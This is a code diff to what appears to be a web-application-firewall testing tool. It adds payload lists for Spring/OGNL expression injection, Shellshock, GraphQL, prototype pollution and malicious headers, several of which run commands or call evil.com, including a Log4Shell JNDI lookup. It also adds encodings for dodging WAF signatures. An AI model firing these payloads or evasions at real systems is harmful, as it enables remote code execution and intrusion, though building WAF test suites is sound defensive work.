@@ -188,6 +188,56 @@ ATTACK_PAYLOADS = {
         "\\nRCPT TO: test@evil.com\\n",
         "test@test.com\\r\\nCC: victim@example.com",
     ],
+    # Spring/Struts expression injection (CVE-2022-22965, CVE-2022-22963, CVE-2017-5638)
+    "Spring/OGNL": [
+        "class.module.classLoader.resources.context.parent.pipeline.first.pattern=test",
+        "class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp",
+        "class.module.classLoader.URLs[0]=0",
+        "${T(java.lang.Runtime).getRuntime().exec('id')}",
+        "T(java.lang.Runtime).getRuntime().exec('id')",
+        "#{T(java.lang.Runtime).getRuntime().exec('id')}",
+        "%{(#a=@java.lang.Runtime@getRuntime()).(#a.exec('id'))}",
+        "${7*7}",
+    ],
+    # Shellshock (CVE-2014-6271 and variants); usually delivered via a request header
+    "Shellshock": [
+        "() { :;}; echo; echo vulnerable",
+        "() { :;}; /bin/bash -c 'id'",
+        "() { :;}; /bin/bash -c 'curl http://evil.com/'",
+        "() { _; } >_[$($())] { echo vulnerable; }",
+        "() { :;}; echo Content-Type: text/plain; echo; /usr/bin/id",
+    ],
+    "File Upload": [name for name in UPLOAD_FILES if name != "hello.txt"],
+    # GraphQL: introspection, batching and injection in the operation itself
+    "GraphQL": [
+        '{"query":"{__schema{types{name}}}"}',
+        '{"query":"{__schema{queryType{name} mutationType{name}}}"}',
+        '{"query":"query{__typename}","extensions":{}}',
+        '[{"query":"{__typename}"},{"query":"{__typename}"},{"query":"{__typename}"}]',
+        '{"query":"mutation{deleteUser(id:1)}"}',
+        '{"query":"{user(id:\\"1 OR 1=1\\"){name email}}"}',
+        '{"query":"{user(name:\\"<script>alert(1)</script>\\"){id}}"}',
+    ],
+    # Prototype pollution: __proto__ / constructor keys in a JSON body
+    "Prototype Pollution": [
+        '{"__proto__":{"polluted":"yes"}}',
+        '{"__proto__":{"isAdmin":true}}',
+        '{"constructor":{"prototype":{"polluted":"yes"}}}',
+        '{"a":{"__proto__":{"polluted":"yes"}}}',
+        '{"__proto__.polluted":"yes"}',
+    ],
+    # Malicious values for specific request headers ("Header: value" each)
+    "HTTP Header": [
+        "Host: evil.com",
+        "X-Forwarded-Host: evil.com",
+        "X-Forwarded-For: 127.0.0.1, 169.254.169.254",
+        "X-Original-URL: /admin",
+        "X-Rewrite-URL: /admin",
+        "X-Forwarded-Proto: javascript:alert(1)",
+        "Referer: () { :;}; echo vulnerable",
+        "User-Agent: ${jndi:ldap://evil.com/a}",
+        "X-Api-Version: %0d%0aSet-Cookie: injected=1",
+    ],
 }
 
 # AWS WAF Managed Rules specific payloads
@@ -430,7 +480,12 @@ AWS_RULE_GROUP_MAP = {
     "CRLF": "General CRLF",
     "SSI": "General SSI",
     "Mail Injection": "General Mail Injection",
+    "Spring/OGNL": "General Spring / OGNL / SpEL",
+    "Shellshock": "General Shellshock",
     "File Upload": "General File Upload",
+    "GraphQL": "General GraphQL",
+    "Prototype Pollution": "General Prototype Pollution",
+    "HTTP Header": "General HTTP Header",
     "Legit-Names": "Legitimate: Names",
     "Legit-Text": "Legitimate: Text",
     "Legit-Technical": "Legitimate: Technical Text",
@@ -449,6 +504,9 @@ REQUEST_SHAPES = {
     "WP-PluginExploit": "path",
     "WP-XMLRPC": "xml",
     "WP-LoginBrute": "form",
+    "GraphQL": "graphql",
+    "Prototype Pollution": "json-raw",
+    "HTTP Header": "raw-header",
 }
 
 # Request shapes that are always sent with a fixed method, whatever the UI selects.
@@ -466,6 +524,9 @@ BASELINE_PAYLOADS = {
     "path": "/waf-tester-baseline",
     "xml": '<?xml version="1.0"?><methodCall><methodName>demo.sayHello</methodName><params></params></methodCall>',
     "form": "testcookie=1",
+    "graphql": '{"query":"{__typename}"}',
+    "json-raw": '{"ok": true}',
+    "raw-header": "X-Test: hello",
 }
 
 # Harmless values that resemble attacks. Blocking one is a false positive.
@@ -524,6 +585,22 @@ def encode_payload(payload, encoding):
     elif encoding == "unicode":
         utf16 = payload.encode("utf-16-be").hex()
         return "".join(f"\\u{utf16[i:i + 4]}" for i in range(0, len(utf16), 4))
+    elif encoding == "mixed-case":
+        # Alternate the case of letters, e.g. SeLeCt, to dodge case-sensitive signatures
+        out, upper = [], False
+        for c in payload:
+            if c.isalpha():
+                out.append(c.upper() if upper else c.lower())
+                upper = not upper
+            else:
+                out.append(c)
+        return "".join(out)
+    elif encoding == "whitespace":
+        # Swap spaces for tabs, which some keyword-boundary rules miss
+        return payload.replace(" ", "\t")
+    elif encoding == "html-entity":
+        # &#60; instead of <, to dodge XSS signatures that match raw characters
+        return "".join(f"&#{ord(c)};" for c in payload)
     return payload
 
 
@@ -659,6 +736,13 @@ def build_request(category, payload, encoding, target_url, injection_point, cust
     if shape == "xml-body":
         headers["Content-Type"] = "application/xml"
         return target_url, headers, payload.encode(), shape
+    if shape in ("graphql", "json-raw"):
+        headers["Content-Type"] = "application/json"
+        return target_url, headers, payload.encode(), shape
+    if shape == "raw-header":
+        name, _, value = payload.partition(":")
+        headers[name.strip()] = value.strip().encode()
+        return base + "/", headers, None, shape
     if shape == "upload":
         filename = payload if payload in UPLOAD_FILES else "shell.php"
         content_type, content = UPLOAD_FILES.get(payload, ("application/x-php", payload))
